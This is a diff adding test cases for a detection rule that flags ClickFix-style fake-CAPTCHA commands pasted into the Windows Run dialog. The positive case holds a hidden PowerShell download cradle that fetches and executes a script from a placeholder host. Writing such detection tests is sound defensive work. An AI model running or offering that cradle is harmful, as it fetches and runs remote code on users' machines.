@@ -1,0 +1,33 @@
+rule: detections/endpoint/ClickFixRunDialogCommand.yaml
+cases:
+  - name: fake CAPTCHA PowerShell download cradle pasted into Run
+    expect: positive
+    expect_rows: 1
+    tables:
+      DeviceRegistryEvents: |
+        datatable(Offset:timespan, DeviceId:string, DeviceName:string, ActionType:string, RegistryKey:string,
+                  RegistryValueName:string, RegistryValueData:string, InitiatingProcessAccountName:string)
+        [
+          -15m, "d1", "laptop-042", "RegistryValueSet",
+          @"HKEY_CURRENT_USER\S-1-5-21-1\Software\Microsoft\Windows\CurrentVersion\Explorer\RunMRU", "a",
+          @"powershell -w hidden -c iex(iwr https://cdn-verify.example/c.ps1) # I am not a robot\1", "jdoe"
+        ]
+        | extend TimeGenerated = now() + Offset
+        | project-away Offset
+  - name: admin opening notepad and plain cmd from Run
+    expect: negative
+    expect_rows: 0
+    tables:
+      DeviceRegistryEvents: |
+        datatable(Offset:timespan, DeviceId:string, DeviceName:string, ActionType:string, RegistryKey:string,
+                  RegistryValueName:string, RegistryValueData:string, InitiatingProcessAccountName:string)
+        [
+          -15m, "d2", "admin-pc", "RegistryValueSet",
+          @"HKEY_CURRENT_USER\S-1-5-21-2\Software\Microsoft\Windows\CurrentVersion\Explorer\RunMRU", "a", @"notepad\1", "admin",
+          -14m, "d2", "admin-pc", "RegistryValueSet",
+          @"HKEY_CURRENT_USER\S-1-5-21-2\Software\Microsoft\Windows\CurrentVersion\Explorer\RunMRU", "b", @"cmd\1", "admin",
+          -14m, "d2", "admin-pc", "RegistryValueSet",
+          @"HKEY_CURRENT_USER\S-1-5-21-2\Software\Microsoft\Windows\CurrentVersion\Explorer\RunMRU", "MRUList", "ba", "admin"
+        ]
+        | extend TimeGenerated = now() + Offset
+        | project-away Offset
